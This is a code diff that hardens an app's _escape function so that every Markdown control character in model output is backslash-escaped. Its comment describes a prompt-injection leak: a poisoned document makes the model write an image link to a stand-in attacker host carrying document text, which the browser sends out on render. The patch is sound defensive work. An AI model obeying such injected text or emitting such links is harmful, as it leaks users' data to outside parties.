@@ -234,9 +234,17 @@ def show_history() -> None:
             show_answer(answer)
 
 
+# Characters with a meaning in Markdown (and ``$`` for math). Escaping every one
+# makes model output render as plain prose: no links, no images, no HTML, no
+# code spans. An image link is the risky one: a poisoned document could make
+# the model write ``![](https://attacker/?d=<document text>)``, and the browser
+# would send that text away just by rendering it.
+_MARKDOWN_SPECIAL = set("\\`*_{}[]()#+-.!|<>$~")
+
+
 def _escape(text: str) -> str:
-    """Keep ``$`` literal so Markdown does not render it as math."""
-    return text.replace("$", "\\$")
+    """``text`` with every Markdown control character backslash-escaped."""
+    return "".join("\\" + ch if ch in _MARKDOWN_SPECIAL else ch for ch in text)
 
 
 # --- page ---------------------------------------------------------------------
